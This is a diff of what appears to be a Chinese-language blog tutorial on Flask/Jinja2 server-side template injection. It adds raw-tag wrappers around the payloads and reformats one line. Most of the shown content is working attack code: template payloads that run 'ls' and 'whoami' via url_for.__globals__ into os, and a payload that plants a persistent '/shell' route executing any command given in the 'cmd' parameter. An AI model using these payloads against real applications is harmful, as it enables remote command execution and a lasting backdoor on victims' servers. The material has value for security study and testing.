@@ -78,18 +78,17 @@ request context实例化后，它会被push到栈_request_ctx_stack中，那我�
 # 构造webshell
 
 python内置了函数url_for，可以利用这个函数寻找可用模块，达到命令执行
-
+{% raw %}
 ```python
 {{url_for.__globals__['__builtins__'].__import__('os').system('ls')}}
 
 {{url_for.__globals__['__builtins__']['eval']("__import__('os').popen('whoami').read()")}}
 ```
-
+{% endraw %}
 那现在就能构造出webshell了
 
 ```python
-url_for.__globals__['__builtins__']['eval'](
-  "app.add_url_rule('/shell', 'shell', lambda:__import__('os').popen(_request_ctx_stack.top.request.args.get('cmd', 'whoami')).read())",{'_request_ctx_stack':url_for.__globals__['_request_ctx_stack'],'app':url_for.__globals__['current_app']})
+url_for.__globals__['__builtins__']['eval']("app.add_url_rule('/shell', 'shell', lambda:__import__('os').popen(_request_ctx_stack.top.request.args.get('cmd', 'whoami')).read())",{'_request_ctx_stack':url_for.__globals__['_request_ctx_stack'],'app':url_for.__globals__['current_app']})
 ```
 
 使用ssti打payload后访问`/shell?cmd=`即可执行命令
